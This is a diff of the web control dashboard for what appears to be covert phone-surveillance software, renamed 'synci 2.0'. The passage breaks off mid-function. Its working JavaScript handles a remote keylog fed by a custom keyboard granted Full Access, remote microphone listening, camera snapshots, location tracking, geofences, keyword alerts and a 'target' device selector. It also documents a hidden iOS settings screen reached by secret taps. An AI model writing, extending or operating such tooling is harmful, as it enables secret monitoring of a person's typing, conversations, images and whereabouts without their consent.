@@ -1,2635 +1,309 @@
 <!doctype html>
-<html>
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<meta name="theme-color" content="#0b0f17">
-<title>Monitor</title>
-<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/leaflet@1.9.3/dist/leaflet.min.css">
+<title>synci 2.0</title>
 <style>
-:root { color-scheme: dark; }
-body { margin:0; background:#0b0f17; color:#e5e7eb; font:15px -apple-system,system-ui,Roboto,sans-serif; padding:10px; }
-button { background:#131a22; border:0; color:#e5e7eb; padding:12px; border-radius:10px; width:100%; font-size:15px; }
-input { background:#131a22; color:#e5e7eb; border:0; border-radius:8px; padding:9px; font-size:14px; }
-.row { display:flex; gap:6px; margin:6px 0; }
-.map { width:100%; height:220px; border-radius:12px; margin:10px 0; }
-#photo { width:100%; max-height:60vh; object-fit:contain; border-radius:12px; display:block; background:#131a22; min-height:10px; cursor:zoom-in; }
-#full { position:fixed; inset:0; background:#000; z-index:100000; display:none; align-items:center; justify-content:center; }
-#full.on { display:flex; }
-#full img { max-width:100%; max-height:100%; object-fit:contain; }
-#log { font:12px ui-monospace,monospace; background:#131a22; border-radius:12px; padding:10px; white-space:pre-wrap; max-height:240px; overflow:auto; }
-.clips { display:grid; grid-template-columns:1fr 1fr; gap:6px; font-size:11px; }
-.cliprow { display:flex; gap:6px; align-items:center; padding:6px; background:#131a22; border-radius:8px; }
-.alert { background:#131a22; border-left:3px solid #475569; border-radius:8px; padding:8px; margin:4px 0; font-size:13px; cursor:pointer; }
-.alert.a-err { border-left-color:#ef4444; }
-.alert.a-ok { border-left-color:#475569; }
-h3 { margin:14px 0 6px; font-size:14px; opacity:.75; }
-.top { display:flex; gap:6px; align-items:center; background:#131a22; border-radius:10px; padding:8px; margin:8px 0; }
-.top select { flex:1; padding:8px; border-radius:8px; background:#0b0f17; color:#e5e7eb; border:0; font-size:14px; }
-.top label { display:flex; gap:4px; align-items:center; font-size:12px; white-space:nowrap; }
-.status { font-size:11px; opacity:.6; text-align:right; margin:2px 0; }
-.tgl { display:flex; align-items:center; gap:6px; font-size:12px; padding:3px 0; }
-#where { font-size:13px; background:#131a22; border-radius:10px; padding:10px; margin:8px 0; }
-@keyframes l360spin { to { transform: rotate(360deg); } }
-#locateBtn.spinning::before { content:''; display:inline-block; width:11px; height:11px; margin-right:6px; border:2px solid currentColor; border-right-color:transparent; border-radius:50%; animation:l360spin .8s linear infinite; vertical-align:-1px; }
-.pl { display:flex; gap:6px; align-items:center; font-size:12px; background:#131a22; border-radius:8px; padding:7px; margin:3px 0; }
-.pl b { flex:1; font-weight:500; }
-.pl span { opacity:.6; }
-.pl button { width:auto; padding:4px 9px; font-size:12px; }
-#detail { position:fixed; inset:0; background:#0b0f17; padding:14px; padding-top:calc(48px + env(safe-area-inset-top)); display:none; overflow:auto; z-index:100000; }
-#detail.on { display:block; }
+:root{color-scheme:dark;--bg:#070b10;--panel:#101821;--line:#223244;--text:#d7e2ee;--muted:#7f93a8;--ok:#44d18a;--warn:#f5b942;--bad:#ff6b6b}
+*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--text);font:12px/1.4 ui-monospace,SFMono-Regular,Menlo,monospace}
+header{position:sticky;top:0;z-index:4;background:rgba(7,11,16,.96);border-bottom:1px solid var(--line);padding:8px 10px;display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+#tabs{display:flex;gap:4px;overflow:auto;padding:6px 8px;border-bottom:1px solid var(--line);position:sticky;top:37px;z-index:3;background:var(--bg)}
+#tabs button,.btn{background:var(--panel);color:var(--text);border:1px solid var(--line);border-radius:6px;padding:6px 9px}
+#tabs button.on{border-color:var(--ok);color:var(--ok)}
+main{padding:10px;max-width:1100px;margin:0 auto}.pane{display:none}.pane.on{display:block}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:9px;margin-bottom:8px}
+.row{display:flex;gap:8px;align-items:center;flex-wrap:wrap}.grow{flex:1}.muted{color:var(--muted)}.ok{color:var(--ok)}.bad{color:var(--bad)}.warn{color:var(--warn)}
+pre{white-space:pre-wrap;word-break:break-word;margin:6px 0 0;color:var(--muted)}
+.krow,.arow,.crow{border-bottom:1px solid var(--line);padding:6px 0;cursor:pointer}.krow:last-child,.arow:last-child,.crow:last-child{border-bottom:0}
+.kmeta{font-size:10px;color:var(--muted);margin-bottom:3px}.ktext{white-space:pre-wrap;overflow-wrap:anywhere}
+#overlay{position:fixed;inset:0;background:rgba(0,0,0,.76);display:none;z-index:10;padding:18px}#overlay.on{display:flex;align-items:center;justify-content:center}
+#overlayBox{background:var(--panel);border:1px solid var(--line);border-radius:10px;max-width:680px;width:100%;max-height:80vh;overflow:auto;padding:12px}
+.micpills{display:flex;gap:6px}.pill{border:1px solid var(--line);border-radius:999px;padding:2px 7px;font-size:10px}.pill.on{border-color:var(--ok);color:var(--ok)}
+input,select{background:#0c141d;color:var(--text);border:1px solid var(--line);border-radius:5px;padding:5px}
 </style>
-<style id="rowfix">.row.actions{flex-wrap:wrap}.row.actions>button{width:auto;flex:1 1 auto;min-width:88px;white-space:nowrap}</style>
-<script>document.addEventListener('DOMContentLoaded',function(){var s=document.getElementById('saveSnap');if(s)s.parentNode.classList.add('actions');});</script>
 </head>
 <body>
-<div id="errstrip" role="alert" style="display:none;flex-shrink:0;background:#7f1d1d;color:#fff;padding:8px 10px;font:12px/1.4 ui-monospace,monospace;white-space:pre-wrap;word-break:break-word"></div>
-<div id="healthBanner" role="status" style="display:none;flex-shrink:0;background:#7f1d1d;color:#fff;padding:8px 10px;font:12px/1.4 ui-monospace,monospace;white-space:pre-wrap;word-break:break-word"></div>
-<button id="unlock" style="width:100%;padding:15px;border-radius:12px;background:#2563eb;color:#fff;font-size:15px;font-weight:600">Tap to Listen/Unlock</button>
-<div class="top">
-<select id="devSel"><option value="*">All devices</option></select>
-<label><input type="checkbox" id="tgt"> target</label>
-</div>
-<div class="status" id="status" aria-live="polite">connecting</div>
-<div class="status" id="relay">relay: connecting</div>
-<div class="top" id="relaybar">
-<button id="relayTermux" style="width:auto;padding:5px 9px;font-size:12px">Open Termux</button>
-<button id="relayTs" style="width:auto;padding:5px 9px;font-size:12px">Open Tailscale</button>
-<input id="relayHost" placeholder="unset" style="flex:1">
-<button id="hostSave" style="width:auto;padding:5px 9px;font-size:12px">Set</button>
-</div>
-<div class="map" id="map"></div>
-<div id="where">no fix yet</div>
-<div id="livebar" style="display:none;align-items:center;gap:10px;background:#131a22;border-radius:10px;padding:10px;margin:10px 0">
-<span id="hb" style="width:10px;height:10px;border-radius:50%;background:#ef4444"></span>
-<div style="flex:1;font-size:13px">Live <span id="timer">0:00</span></div>
-<button id="mute" style="width:auto;padding:4px 10px;font-size:12px">Mute</button>
-<button id="hi" type="button" style="width:auto;padding:4px 10px;font-size:11px;background:transparent;border:1px solid #334155;color:inherit">headphone</button>
-</div>
-<img id="photo" role="button" tabindex="0" aria-label="Open camera snapshot" alt="camera snapshot">
-<div id="photocap" class="status"></div>
-<div id="full"><img id="fullimg" alt="snapshot preview"></div>
-<div id="shots" class="clips"></div>
-<div class="row" id="actionBar">
-<button id="listen">Listen</button>
-<button id="hold">Hold</button>
-<button id="snap">Snap</button>
-<button id="flip">Flip Cam</button>
-<button id="liveCam">Live</button>
-</div>
-<div class="row">
-<span style="flex:1;font-size:13px;align-self:center">Mic mode</span>
-<select id="micMode" style="flex:1;padding:8px;border-radius:8px;background:#131a22;color:#e5e7eb;border:0">
-<option value="onDemand">On demand</option>
-<option value="voiceTrigger" selected>Voice trigger</option>
-<option value="burst">Burst</option>
-<option value="always">Always on</option>
-</select>
-</div>
-<div class="row">
-<span style="flex:1;font-size:13px;align-self:center">Clip retention (days)</span>
-<input id="retDays" type="number" min="1" max="90" value="90" style="width:72px">
-</div>
-<div class="row">
-<span style="flex:1;font-size:13px;align-self:center">Clip disk cap (MB)</span>
-<input id="capMb" type="number" min="50" max="4000" value="500" style="width:72px">
-</div>
-<div class="row">
-<button id="saveSnap">Save snapshot</button>
-<button id="locBtn">Refresh</button>
-<button id="locateBtn">Locate</button>
-<button id="recentre">Centre</button>
-<button id="histBtn">History</button>
-<button id="export">Export history</button>
-<button id="clear">Clear feed</button>
-<button id="update">Update</button>
-<button id="folder">Folder</button>
-<button id="webDash">Web Dashboard</button>
-</div>
-<h3 id="placesHead">Places (geofence)</h3>
-<div id="places"></div>
-<div class="row">
-<input id="placeName" placeholder="name" style="flex:1">
-<input id="placeR" value="200" style="width:64px">
-<button id="addPlace" style="width:auto;white-space:nowrap">Add at last fix</button>
-</div>
-<h3 id="kwsHead">Keywords</h3>
-<div id="kws"></div>
-<div class="row">
-<input id="kw" placeholder="keyword" style="flex:1">
-<button id="addKw" style="width:auto">Add</button>
-</div>
-<div id="alerts"></div>
-<details style="margin:12px 0"><summary style="font-size:13px;opacity:.75">Toggles</summary><div id="toggles"></div></details>
-<details id="diagBox" style="margin:12px 0"><summary style="font-size:13px;opacity:.75">Diagnostics</summary><div class="row"><button id="diagLoad" style="width:auto;padding:5px 9px;font-size:12px">Refresh</button><button id="diagDoctor" style="width:auto;padding:5px 9px;font-size:12px">Doctor</button><button id="diagCopy" style="width:auto;padding:5px 9px;font-size:12px">Copy</button><span id="diagInfo" class="status" style="flex:1"></span></div><div id="diag"></div></details>
-<button id="pairBtn">Pair device</button>
-<h3 id="clipsHead">Clips</h3>
-<div id="clips"></div>
-<h3 id="logHead">Keylog</h3>
-<div id="log"></div>
-<script src="https://cdn.jsdelivr.net/npm/leaflet@1.9.3/dist/leaflet.min.js"></script>
+<header>
+  <b>synci 2.0</b>
+  <span id="wsState" class="muted">connecting</span>
+  <span class="grow"></span>
+  <span id="micOn" class="pill">mic on: ?</span>
+  <span id="micEngine" class="pill">engine: ?</span>
+  <button class="btn" id="listenBtn">Listen</button>
+  <button class="btn" id="stopBtn">Stop</button>
+  <button class="btn" id="snapBtn">Snap</button>
+  <button class="btn" id="frontBtn">Front</button>
+  <button class="btn" id="locateBtn">Locate</button>
+</header>
+<nav id="tabs">
+  <button data-p="live" class="on">Live</button>
+  <button data-p="keylog">Keylog</button>
+  <button data-p="alerts">Alerts</button>
+  <button data-p="clips">Clips</button>
+  <button data-p="doctor">Doctor</button>
+  <button data-p="config">Config</button>
+</nav>
+<main>
+  <section id="pane-live" class="pane on">
+    <div class="card"><div class="row"><b>Status</b><span id="bootInfo" class="muted">boot -</span><span class="grow"></span><span id="healthLine" class="muted">health -</span></div><div id="diagTail"><pre>no diag yet</pre></div></div>
+    <div class="card"><b>Location</b><div id="locBox" class="muted">no fix yet</div><div id="locTrail" class="muted"></div></div>
+    <div class="card"><b>Latest photo</b><div><img id="photo" alt="photo" style="max-width:100%;max-height:280px;display:none;border-radius:6px"></div><span id="photoMeta" class="muted">no photo yet</span></div>
+    <div class="card"><b>Recent keylog</b><div id="liveKeys" class="muted">nothing yet</div></div>
+  </section>
+  <section id="pane-keylog" class="pane"><div class="card"><div class="row"><b>Keylog</b><span id="keyCount" class="muted">0</span></div><div id="keylist"></div></div></section>
+  <section id="pane-alerts" class="pane"><div class="card"><div class="row"><b>Alerts</b><span id="alertCount" class="muted">0</span></div><div id="alerts"></div></div></section>
+  <section id="pane-clips" class="pane"><div class="card"><div class="row"><b>Clips</b><span id="clipCount" class="muted">0</span></div><div id="clips"></div></div></section>
+  <section id="pane-doctor" class="pane"><div class="card"><b>Doctor</b><pre id="doctorBox">waiting</pre></div></section>
+  <section id="pane-config" class="pane"><div class="card"><b>Config</b><p class="muted">Protocol: sync2 wire v1. Toggles live on the iOS hidden settings screen (5 taps top-left in 3s).</p><pre id="configBox">-</pre></div></section>
+</main>
+<div id="overlay"><div id="overlayBox"><div class="row"><b id="overTitle"></b><span class="grow"></span><button class="btn" id="overClose">Close</button></div><pre id="overBody"></pre></div></div>
 <script>
-function showErrorStrip(message) {
-  var text = String(message == null ? 'unknown error' : message);
-  var el = document.getElementById('errstrip');
-  if (!el) {
-    el = document.createElement('div');
-    el.id = 'errstrip';
-    el.setAttribute('role', 'alert');
-    el.style.cssText = 'display:none;flex-shrink:0;background:#7f1d1d;color:#fff;padding:8px 10px;font:12px/1.4 ui-monospace,monospace;white-space:pre-wrap;word-break:break-word';
-    var host = document.body;
-    if (host) host.insertBefore(el, host.firstChild);
-  }
-  if (!el) return;
-  el.style.display = 'block';
-  el.textContent = text;
+/* testable-begin */
+var RATE = 16000;
+function micPills(state) {
+  var s = state && typeof state === 'object' ? state : {};
+  return { on: !!s.on, engine: !!s.engine, labelOn: 'mic on: ' + (s.on === undefined ? '?' : (s.on ? 'yes' : 'no')), labelEngine: 'engine: ' + (s.engine === undefined ? '?' : (s.engine ? 'yes' : 'no')) };
 }
-window.showErrorStrip = showErrorStrip;
-window.onerror = function (m, s, l) {
-  showErrorStrip('JS ERROR: ' + m + (l ? ' line ' + l : ''));
-  var e = document.getElementById("status");
-  if (e) e.textContent = "JS ERROR: " + m + " line " + l;
-};
-window.__out = [];
-function browserSave(name, href) {
-  try {
-    var a = document.createElement('a');
-    a.href = href; a.download = name;
-    document.body.appendChild(a); a.click(); a.remove();
-    return true;
-  } catch (e) { return false; }
-}
-var B = window.Android || {
-  send: function (o) { window.__out.push(o); if (window.__out.length > 300) window.__out.shift(); },
-  save: function (n, t) { return browserSave(n, 'data:application/json;charset=utf-8,' + encodeURIComponent(t)); },
-  saveB64: function (n, b) { return browserSave(n, 'data:image/jpeg;base64,' + b); },
-  saveClip: function (n, b) { return browserSave(n, 'data:audio/wav;base64,' + b); },
-  notify: function (t, b) { window.__out.push({ __native: 'notify', title: t, body: b }); },
-  version: function () { return 'native'; },
-  checkUpdate: function () { window.__out.push({ __native: 'update' }); }
-};
-var TOK = (function () { try { var u = new URLSearchParams(location.search).get('t'); if (u) { localStorage.setItem('l360.tok', u); return u; } } catch (e) {} return localStorage.getItem('l360.tok') || ''; })();
-if (!TOK && window.Android && window.Android.token) TOK = window.Android.token();
-var ws = null;
-if (window.Android && window.Android.send) {
-ws = { readyState: 1, send: function (o) { window.Android.send(o); } };
-} else {
-if (!TOK) { TOK = (prompt('viewer token') || '').trim(); try { localStorage.setItem('l360.tok', TOK); } catch (e) {} }
-}
-var last = null;
-var outq = [];
-var outqDropped = 0;
-function lsGet(k, d) { try { var v = localStorage.getItem(k); return v ? JSON.parse(v) : d; } catch (e) { return d; } }
-function lsSet(k, v) { try { localStorage.setItem(k, JSON.stringify(v)); } catch (e) {} }
-var CAP = { alerts: 200, clips: 40, log: 400 };
-var state = {
-shots: lsGet('l360.shots', []),
-alerts: lsGet('l360.alerts', []),
-clips: lsGet('l360.clips', []),
-log: lsGet('l360.log', []),
-devs: lsGet('l360.devs', []),
-sel: lsGet('l360.sel', '*')
-};
-var places = lsGet('l360.places', []);
-var addrcache = lsGet('l360.addr', {});
-/* l360-testable-begin */
-var logKeys = Object.create(null);
-var frameCount = 0, lastFrameAt = 0;
-var pcmFrames = 0;
-var lastRelayStatus = '', lastRelayNote = '';
-function relayStateFrom(readyState, lastStatus) {
-  if (readyState !== 1) return 'down';
-  var s = String(lastStatus == null ? '' : lastStatus).trim().toLowerCase();
-  if (!s) return 'connecting';
-  if (s === 'up' || s === 'connected' || s === 'ok' || s === 'online') return 'connected';
-  if (s === 'down' || s.indexOf('down') === 0 || s === 'fatal') return 'down';
-  return 'connecting';
-}
-function logKind(m) {
-  if (!m || typeof m !== 'object') return 'event';
-  if (m.type === 'keys') return 'key';
-  var known = ['ocr','hist','call','apps','net','photoLoc','battery','power','airplane','boot','wifi','clipboard','motion','gps','loc','mic','camera','session','status','alert','photo','jpeg','clip','media-error','pcm'];
-  return known.indexOf(m.type) >= 0 ? m.type : 'event';
-}
-function logKey(text, dev, at) {
-  var raw = String(at == null ? '' : at) + '\u0001' + String(dev || '') + '\u0001' + String(text || '');
-  var bytes = [];
-  for (var i = 0; i < raw.length; i++) {
-    var code = raw.charCodeAt(i);
-    if (code >= 0xD800 && code <= 0xDBFF && i + 1 < raw.length) {
-      var next = raw.charCodeAt(i + 1);
-      if (next >= 0xDC00 && next <= 0xDFFF) {
-        code = 0x10000 + ((code - 0xD800) << 10) + (next - 0xDC00);
-        i++;
-      } else { code = 0xFFFD; }
-    } else if (code >= 0xD800 && code <= 0xDFFF) {
-      code = 0xFFFD;
-    }
-    if (code < 0x80) bytes.push(code);
-    else if (code < 0x800) bytes.push(0xC0 | (code >> 6), 0x80 | (code & 0x3F));
-    else if (code < 0x10000) bytes.push(0xE0 | (code >> 12), 0x80 | ((code >> 6) & 0x3F), 0x80 | (code & 0x3F));
-    else bytes.push(0xF0 | (code >> 18), 0x80 | ((code >> 12) & 0x3F), 0x80 | ((code >> 6) & 0x3F), 0x80 | (code & 0x3F));
-  }
-  var h = 2166136261;
-  for (var j = 0; j < bytes.length; j++) {
-    h ^= bytes[j];
-    h = Math.imul(h, 16777619);
-  }
-  return (h >>> 0).toString(16) + ':' + bytes.length;
-}
-function ageLabel(seconds) {
-  var s = Math.max(0, Math.floor(Number(seconds) || 0));
-  if (s <= 90) return s + 's ago';
-  if (s < 3600) return Math.floor(s / 60) + 'm ago';
-  if (s < 86400) return Math.floor(s / 3600) + 'h ago';
-  return Math.floor(s / 86400) + 'd ago';
-}
-function stale(seconds) { return Number(seconds) > 60; }
-function noFix(seconds) { return Number(seconds) > 600; }
-var lastWhereText = '', lastWhereDev = '', whereSince = Date.now(), whereTicker = null;
-function statusNote(m) {
-  if (!m || m.type !== 'status') return null;
-  if (m.online) return 'device connected';
-  return 'no device connected' + (m.note ? ' - ' + m.note : '');
-}
-function safeHandle(fn, m, onErr) {
-  try { fn(m); return true; }
-  catch (e) {
-    var msg = e && e.message ? e.message : String(e);
-    if (typeof onErr === 'function') onErr(msg);
-    return false;
-  }
-}
-function coordKey(lat, lng) {
-  var a = Number(lat), b = Number(lng);
-  if (!isFinite(a) || !isFinite(b)) return null;
-  return a.toFixed(4) + ',' + b.toFixed(4);
-}
-function wallClockHHMM(ms) {
-  var d = new Date(Number(ms));
-  if (!isFinite(d.getTime())) return '--:--';
-  var hh = d.getHours(), mm = d.getMinutes();
-  return (hh < 10 ? '0' : '') + hh + ':' + (mm < 10 ? '0' : '') + mm;
-}
-function displayKeylogText(text) {
-  var s = String(text == null ? '' : text);
-  var m = s.match(/^boot uptime=([0-9]+)s(.*)$/);
-  if (m) return 'boot · uptime=' + m[1] + 's' + m[2];
-  return s;
-}
-function clipHealthText(c) {
-  if (!c || !c.lastAt) return 'last - s · - KB';
-  return 'last ' + (Number(c.lastDurMs || 0) / 1000).toFixed(1) + ' s · ' + (Number(c.lastBytes || 0) / 1024).toFixed(1) + ' KB';
-}
-function healthBannerMessages(health) {
-  var out = [];
-  if (health && typeof health.mic === 'string' && health.mic) out.push(health.mic);
-  if (health && typeof health.camera === 'string' && health.camera) out.push(health.camera);
-  return out;
-}
-function renderHealthBanner(health) {
-  var el = (typeof document !== 'undefined' && document.getElementById) ? document.getElementById('healthBanner') : null;
-  if (!el) return;
-  var msgs = healthBannerMessages(health);
-  el.textContent = '';
-  if (!msgs.length) { el.style.display = 'none'; return; }
-  el.style.display = 'block';
-  if (!document.createElement) { el.textContent = msgs.join('\n'); return; }
-  msgs.forEach(function (msg) {
-    var d = document.createElement('div');
-    d.className = 'healthMsg';
-    d.textContent = msg;
-    el.appendChild(d);
-  });
-  var b = document.createElement('button');
-  b.id = 'healthOpenSettings'; b.type = 'button'; b.textContent = 'Open Settings';
-  b.onclick = function () { if (typeof send === 'function') send({ type: 'cmd', cmd: 'openSettings' }); };
-  el.appendChild(b);
-}
-function keylogHealthText(k) {
-  k = k || {};
-  var s = 'state: ' + (k.state || 'unknown') + ' · inserts: ' + (k.inserts == null ? '-' : k.inserts) + ' · lastStatus: ' + (k.lastStatus == null ? '-' : k.lastStatus) + ' · host: ' + (k.host || '-');
-  if (k.state === 'keyboard not selected' || k.state === 'full access off') {
-    s += ' — Settings > General > Keyboard > Keyboards > sync Keys, then allow Full Access';
-  }
-  return s;
-}
-function keylogNewestLine(row) {
-  if (!row) return '';
-  return wallClockHHMM(row.t) + ' ' + displayKeylogText(row.text);
-}
-function bootLine(m) {
-  var n = m && m.uptime != null ? m.uptime : '?';
-  return 'boot · uptime=' + n + 's' + (m && m.rebooted ? ' · REBOOTED' : '');
-}
-function shortAge(seconds) {
-  var s = Math.max(0, Math.floor(Number(seconds) || 0));
-  if (s < 60) return s + 's';
-  if (s < 3600) return Math.floor(s / 60) + 'm';
-  if (s < 86400) return Math.floor(s / 3600) + 'h';
-  return Math.floor(s / 86400) + 'd';
-}
-function audioDiagText(kind, state) {
-  var out = {};
-  if (state && typeof state === 'object') {
-    ['label','listening','micOn','micHeard','liveStream','audioBlocked'].forEach(function (k) {
-      if (state[k] !== undefined) out[k] = state[k];
-    });
-  }
-  return 'audio ' + String(kind || 'state') + ' ' + JSON.stringify(out);
-}
-function audioDiag(kind, state) {
-  try { if (typeof console !== 'undefined' && console.log) console.log(audioDiagText(kind, state)); } catch (e) {}
-}
-function audioButtonLabel(listening, micOn, micHeard, liveStream) {
-  if (listening || micHeard) return 'Audio ON - tap to stop';
-  if (micOn) return 'Audio ON - waiting for audio';
-  if (liveStream) return 'Audio ON - waiting for device';
-  return 'Audio OFF - tap to start';
-}
-function relayHostDisplay(configured, boundHost, connected) {
-  var c = String(configured == null ? '' : configured).trim();
-  if (c) return c;
-  if (connected) {
-    var h = String(boundHost == null ? '' : boundHost).trim();
-    if (h) return h;
-  }
-  return 'unset';
-}
-function settingSentStatus(key, label, on) {
-  return 'sent ' + String(label || key) + ' = ' + (on ? 'on' : 'off');
-}
-function updateLogText(s) { return 'update: ' + String(s == null ? '' : s); }
-function bootLines(msgs) {
-  if (!Array.isArray(msgs)) return [];
-  return msgs.filter(function (m) { return m && m.type === 'boot'; }).map(bootLine);
-}
-function histNewestFirst(rows) {
-  var out = Array.isArray(rows) ? rows.slice() : [];
-  out.sort(function (a, b) { return ((b && b.t) || 0) - ((a && a.t) || 0); });
-  return out;
-}
-function confirmText(kind) {
-  if (kind === 'clear') return 'Clear all alerts, clips, keylog, snapshots and saved browser data?';
-  if (kind === 'place') return 'Delete this place?';
-  if (kind === 'keyword') return 'Delete this keyword?';
-  return null;
-}
-function saveResult(ok, error) {
-  return ok ? 'saved to Downloads' : (error || 'save failed');
-}
-function appendKeys(snapshot, now) {
-  if (!snapshot || !Array.isArray(snapshot.keys)) return 0;
-  var t = typeof now === 'number' ? now : Date.now();
-  var at = snapshot.at != null ? snapshot.at : 0;
-  var rawKeys = snapshot.keys;
-  var rawIds = Array.isArray(snapshot.keyIds) ? snapshot.keyIds : (Array.isArray(snapshot.lineIds) ? snapshot.lineIds : []);
-  var rawAts = Array.isArray(snapshot.keyAts) ? snapshot.keyAts : (Array.isArray(snapshot.ats) ? snapshot.ats : []);
-  var rawSessions = Array.isArray(snapshot.keySessions) ? snapshot.keySessions : (Array.isArray(snapshot.sessions) ? snapshot.sessions : []);
-  var added = 0;
-  // Relay snapshots are newest-first; append oldest-first so backfill keeps order.
-  for (var i = rawKeys.length - 1; i >= 0; i--) {
-    var raw = rawKeys[i];
-    var text = String(raw && raw.text !== undefined ? raw.text : raw);
-    var d = String(raw && raw.dev ? raw.dev : (snapshot.dev || ''));
-    var kid = rawIds[i] != null ? String(rawIds[i]).trim().slice(0, 100) : '';
-    var lineAt = metaTimeMs(rawAts[i]);
-    var key = kid ? ('id:' + kid) : logKey(text, d, lineAt);
-    if (logKeys[key]) continue;
-    logKeys[key] = 1;
-    var row = { t: lineAt || (t + (rawKeys.length - 1 - i)), text: text, d: d, kind: 'key', key: key };
-    if (kid) row.id = kid;
-    if (rawSessions[i]) row.session = String(rawSessions[i]).slice(0, 32);
-    state.log.push(row);
-    added++;
-  }
-  if (added) {
-    trim(); persist();
-    if (typeof renderLog === 'function') renderLog();
-  }
-  return added;
-}
-function alertTime(ts, now) {
-  var n = Number(ts);
-  if (!isFinite(n) || n <= 0) return typeof now === 'number' ? now : Date.now();
-  return n;
-}
-function filterShots(shots, sel) {
-  return (Array.isArray(shots) ? shots : []).filter(function (x) {
-    return !sel || sel === '*' || !x || !x.d || x.d === sel;
-  });
-}
-function keylogNewHeadRows(previousKeys, rows) {
+function alertKey(a) { return String(a && a.at || '') + '|' + String(a && a.title || '') + '|' + String(a && a.reason || ''); }
+function mergeAlerts(prev, incoming) {
+  var out = Array.isArray(prev) ? prev.slice() : [];
   var seen = Object.create(null);
-  (Array.isArray(previousKeys) ? previousKeys : []).forEach(function (k) { if (k) seen[String(k)] = 1; });
-  return (Array.isArray(rows) ? rows : []).filter(function (e) {
-    var k = String(e && (e.id || e.key || (String(e.t || '') + '|' + String(e.text || ''))) || '');
-    if (k && seen[k]) return false;
-    if (k) seen[k] = 1;
-    return true;
-  });
-}
-function utf8Base64(text) {
-  var raw = String(text == null ? '' : text);
-  var bytes = null;
-  try { if (typeof TextEncoder !== 'undefined') bytes = new TextEncoder().encode(raw); } catch (e) {}
-  if (!bytes) {
-    var bin = unescape(encodeURIComponent(raw));
-    bytes = new Uint8Array(bin.length);
-    for (var i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
-  }
-  var s = '';
-  for (var j = 0; j < bytes.length; j += 0x8000) s += String.fromCharCode.apply(null, bytes.subarray(j, j + 0x8000));
-  return btoa(s);
-}
-function noteReceivedFrame(now) {
-  frameCount += 1;
-  lastFrameAt = typeof now === 'number' ? now : Date.now();
-  return frameCount;
-}
-function resetFrameCount() { frameCount = 0; return frameCount; }
-function frameAgeSeconds(now) {
-  if (!lastFrameAt) return null;
-  var t = typeof now === 'number' ? now : Date.now();
-  return Math.max(0, Math.floor((t - lastFrameAt) / 1000));
-}
-function frameStatus(now) {
-  if (!lastFrameAt) return 'camera no data';
-  var age = frameAgeSeconds(now);
-  if (age > 60) return 'camera stale — ' + shortAge(age);
-  return '';
-}
-var ac = null, playhead = 0, RATE = 16000;
-var micOn = false, micHeard = false, micTimer = null;
-var listening = false, muted = false, audioBlocked = false;
-var MIC_TIMEOUT_MS = 10000;
-var micMachine = { phase: 'idle', at: 0, id: '', reason: '' };
-var micAckTimer = null;
-function micNext(state, event, now) {
-  state = state && state.phase ? state : { phase: 'idle', at: 0, id: '', reason: '' };
-  event = event || {};
-  if (typeof event === 'string') event = { type: event };
-  var t = typeof now === 'number' ? now : Date.now();
-  var out = { phase: state.phase || 'idle', at: state.at || 0, id: state.id || '', reason: state.reason || '' };
-  var type = event.type || '';
-  if (type === 'send') { out.phase = 'sent'; out.at = t; out.id = event.id || ''; out.reason = ''; }
-  else if (type === 'ack') {
-    if ((out.phase === 'sent' || out.phase === 'acked') && (!out.id || !event.id || String(event.id) === String(out.id))) out.phase = 'acked';
-  } else if (type === 'live') {
-    if (out.phase === 'sent' || out.phase === 'acked' || out.phase === 'live') out.phase = 'live';
-  } else if (type === 'denied') { out.phase = 'denied'; out.reason = event.reason || 'permission denied'; }
-  else if (type === 'stop') { out.phase = 'idle'; out.id = ''; out.reason = ''; out.at = 0; }
-  else if (type === 'timeout') {
-    var ms = event.ms == null ? MIC_TIMEOUT_MS : Number(event.ms);
-    if ((out.phase === 'sent' || out.phase === 'acked') && t - out.at >= ms) out.phase = 'timeout';
-  }
-  return out;
-}
-function micLabel(state) {
-  var phase = typeof state === 'string' ? state : ((state && state.phase) || 'idle');
-  if (phase === 'sent') return 'mic sent';
-  if (phase === 'acked') return 'mic acked';
-  if (phase === 'live') return 'Mic live';
-  if (phase === 'timeout') return 'mic timeout - no live audio after 10 s';
-  if (phase === 'denied') return 'mic denied - ' + ((state && state.reason) || 'permission denied');
-  return 'Mic stopped';
-}
-function clearMicAckTimer() { if (micAckTimer) { clearTimeout(micAckTimer); micAckTimer = null; } }
-function normalizeClip(c) {
-  return { t: c.at || c.t || Date.now(), name: c.name || 'clip', d: c.dev || c.d || '',
-           url: c.url || '', b64: c.b64 || '', seconds: c.seconds || 0,
-           session: c.session || '-', bytes: c.bytes || 0 };
-}
-function clipKey(c) { return (c && (c.name || c.url || c.t)) || ''; }
-function mergeClips(list) {
-  if (!Array.isArray(list)) return;
-  var by = {}, out = [];
-  state.clips.forEach(function (c) {
-    var k = clipKey(c);
-    if (!by[k]) { by[k] = c; out.push(c); return; }
-    var o = by[k];
-    if (!o.url && c.url) o.url = c.url;
-    if (!o.b64 && c.b64) o.b64 = c.b64;
-    if (!o.seconds && c.seconds) o.seconds = c.seconds;
-    if ((!o.session || o.session === '-') && c.session && c.session !== '-') o.session = c.session;
-    if (!o.bytes && c.bytes) o.bytes = c.bytes;
-    if (!o.d && c.d) o.d = c.d;
-  });
-  list.forEach(function (raw) {
-    var c = normalizeClip(raw), k = clipKey(c), old = by[k];
-    if (old) {
-      old.t = c.t || old.t; old.name = c.name || old.name; old.d = c.d || old.d;
-      old.url = c.url || old.url; old.b64 = c.b64 || old.b64;
-      old.seconds = c.seconds || old.seconds;
-      if (c.session && c.session !== '-') old.session = c.session;
-      old.bytes = c.bytes || old.bytes;
-    } else {
-      by[k] = c; out.push(c);
-    }
-  });
-  out.sort(function (a, b) { return (b.t || 0) - (a.t || 0); });
-  state.clips = out;
-  trim(); persist(); renderClips();
-}
-function clipSrc(c) {
-  if (!c) return '';
-  if (c.url) return c.url.charAt(0) === '/' ? ((location.protocol === 'file:' ? 'http://127.0.0.1:8080' : '') + c.url) : c.url;
-  return c.b64 ? 'data:audio/wav;base64,' + c.b64 : '';
-}
-function clipsForAlert(a) {
-  if (!a || !a.session || a.session === '-') return [];
-  return state.clips.filter(function (c) { return c.session === a.session; });
-}
-function paintMicStatus() {
-  var hi = document.getElementById('hi');
